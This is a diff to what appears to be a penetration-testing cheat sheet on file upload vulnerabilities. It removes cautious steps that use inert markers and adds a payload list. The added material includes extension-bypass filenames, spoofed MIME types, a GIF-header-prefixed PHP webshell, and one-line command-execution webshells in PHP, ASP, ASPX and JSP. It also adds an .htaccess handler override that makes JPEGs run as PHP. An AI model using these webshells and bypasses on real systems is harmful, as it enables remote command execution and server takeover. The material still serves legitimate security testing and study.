@@ -37,125 +37,180 @@ File upload flaws arise when an application stores or serves user-supplied files
 
 <details open>
 
-<summary>Multipart and Filename Controls</summary>
+<summary>Extension Bypass</summary>
 
-{% code title="Upload a harmless text marker" overflow="wrap" %}
-```bash
-curl -i 'https://app.example/api/upload' -b session.txt -F 'file=@marker.txt;type=text/plain'
-```
-{% endcode %}
-
-Use a local file containing a unique marker, then record its storage identifier and retrieval URL.
-
-{% code title="Override the multipart filename" overflow="wrap" %}
-```bash
-curl -i 'https://app.example/api/upload' -b session.txt -F 'file=@marker.txt;filename=marker.txt.jpg;type=image/jpeg'
-```
-{% endcode %}
-
-The multipart filename and media type are client controlled. A JPEG label does not create a JPEG.
-
-{% code title="Compare filename normalization" overflow="wrap" %}
+{% code title="Double extension" overflow="wrap" %}
 ```text
-marker.jpg
-marker.JPG
-marker.jpg.txt
-marker.txt.jpg
-marker.jpg.
-filename="marker.jpg "
+shell.php.jpg
 ```
 {% endcode %}
 
-Acceptance depends on the validation and storage platform. Trailing dots and spaces have platform-specific behavior.
-
-{% code title="Probe executable extension handling" overflow="wrap" %}
+{% code title="Null byte bypass (old servers)" overflow="wrap" %}
 ```text
-marker.php
-marker.phtml
-marker.aspx
-marker.jsp
+shell.php%00.jpg
 ```
 {% endcode %}
 
-A filename is not proof of execution. First check accepted extensions and serving location.
+{% code title="Case variation" overflow="wrap" %}
+```text
+shell.pHp
+```
+{% endcode %}
+
+{% code title="Alternative PHP extension" overflow="wrap" %}
+```text
+shell.php5
+```
+{% endcode %}
+
+{% code title="PHTML extension" overflow="wrap" %}
+```text
+shell.phtml
+```
+{% endcode %}
+
+{% code title="Backup extension trick" overflow="wrap" %}
+```text
+shell.php.bak
+```
+{% endcode %}
+
+{% code title="Windows" overflow="wrap" %}
+```text
+shell.php::$DATA
+```
+{% endcode %}
+
+{% code title="Newline character in filename" overflow="wrap" %}
+```text
+shell.php%0a
+```
+{% endcode %}
+
+{% code title="Windows" overflow="wrap" %}
+```text
+shell.php.
+```
+{% endcode %}
+
+{% code title="Windows" overflow="wrap" %}
+```text
+shell.php 
+```
+{% endcode %}
+
+{% code title="SSI extension" overflow="wrap" %}
+```text
+shell.shtml
+```
+{% endcode %}
+
+{% code title="Semicolon separator (Apache misconfig)" overflow="wrap" %}
+```text
+shell.php;.jpg
+```
+{% endcode %}
 
 </details>
 
 <details open>
 
-<summary>Content and Parser Controls</summary>
+<summary>MIME Type Spoofing</summary>
 
-{% code title="Inspect real file type locally" overflow="wrap" %}
-```bash
-file marker.jpg
-exiftool marker.jpg
-```
-{% endcode %}
-
-Use a genuine image baseline to distinguish content validation from extension checks.
-
-{% code title="Test an inert PHP execution marker" overflow="wrap" %}
-```php
-<?php echo "upload-execution-marker"; ?>
-```
-{% endcode %}
-
-If a permitted upload is interpreted as PHP, the output marker demonstrates code interpretation without accepting commands.
-
-{% code title="Compare magic bytes with complete structure" overflow="wrap" %}
+{% code title="Spoofed MIME type in multipart" overflow="wrap" %}
 ```text
-GIF89a
+Content-Type: image/jpeg (with PHP content)
 ```
 {% endcode %}
 
-A signature prefix alone is not a valid image. Check whether the application actually decodes and re-encodes the file.
-
-{% code title="Probe active SVG rendering" overflow="wrap" %}
-```xml
-<svg xmlns="http://www.w3.org/2000/svg" onload="alert('upload-marker')"><text y="20">Upload marker</text></svg>
+{% code title="Spoofed PNG MIME type" overflow="wrap" %}
+```text
+Content-Type: image/png (with PHP content)
 ```
 {% endcode %}
 
-Execution depends on how the SVG is embedded or navigated to, its origin, CSP, and download headers.
+{% code title="GIF magic bytes + PHP payload" overflow="wrap" %}
+```text
+Content-Type: image/gif (with GIF89a; header + PHP)
+```
+{% endcode %}
+
+{% code title="GIF magic bytes prepended to webshell" overflow="wrap" %}
+```text
+GIF89a;<?php system($_GET["cmd"]); ?>
+```
+{% endcode %}
 
 </details>
 
 <details open>
 
-<summary>Storage and Retrieval</summary>
+<summary>Webshell Payloads</summary>
 
-{% code title="Inspect serving headers" overflow="wrap" %}
-```bash
-curl -i 'https://app.example/uploads/FILE_ID'
-```
-{% endcode %}
-
-Check Content-Type, Content-Disposition, X-Content-Type-Options, and whether files share the application's origin.
-
-{% code title="Check file ownership" overflow="wrap" %}
-```bash
-curl -i 'https://app.example/uploads/FILE_B' -b account-a.txt
-```
-{% endcode %}
-
-Use two test accounts to compare authorization on upload, metadata, and download endpoints.
-
-{% code title="Check a traversal-shaped filename" overflow="wrap" %}
+{% code title="PHP" overflow="wrap" %}
 ```text
-Content-Disposition: form-data; name="file"; filename="../upload-marker.txt"
+<?php system($_GET["cmd"]); ?>
 ```
 {% endcode %}
 
-Observe the final stored name. A rewritten basename indicates normalization; do not infer traversal from acceptance.
-
-{% code title="Compare duplicate filenames" overflow="wrap" %}
-```bash
-curl -i 'https://app.example/api/upload' -b account-a.txt -F 'file=@marker.txt;filename=upload-marker.txt'
-curl -i 'https://app.example/api/upload' -b account-b.txt -F 'file=@marker.txt;filename=upload-marker.txt'
+{% code title="PHP" overflow="wrap" %}
+```text
+<?php echo shell_exec($_GET["cmd"]); ?>
 ```
 {% endcode %}
 
-Check whether unique storage keys prevent unintended overwrites across accounts.
+{% code title="PHP" overflow="wrap" %}
+```text
+<?=`$_GET[0]`?>
+```
+{% endcode %}
+
+{% code title="ASP" overflow="wrap" %}
+```text
+<% eval request("cmd") %>
+```
+{% endcode %}
+
+{% code title="ASPX" overflow="wrap" %}
+```text
+<%@ Page Language="C#"%><%System.Diagnostics.Process.Start("cmd.exe","/c "+Request["c"]);%>
+```
+{% endcode %}
+
+{% code title="JSP" overflow="wrap" %}
+```text
+<%Runtime.getRuntime().exec(request.getParameter("cmd"));%>
+```
+{% endcode %}
 
 </details>
 
+<details open>
+
+<summary>Content Validation Bypass</summary>
+
+{% code title="Metadata injection in valid image" overflow="wrap" %}
+```text
+Embed PHP in EXIF data of real JPEG
+```
+{% endcode %}
+
+{% code title="Image polyglot bypass" overflow="wrap" %}
+```text
+Polyglot file: valid JPEG + PHP code in comment
+```
+{% endcode %}
+
+{% code title="Apache" overflow="wrap" %}
+```text
+.htaccess: AddType application/x-httpd-php .jpg
+```
+{% endcode %}
+
+{% code title="IIS" overflow="wrap" %}
+```text
+web.config with PHP handler mapping
+```
+{% endcode %}
+
+</details>
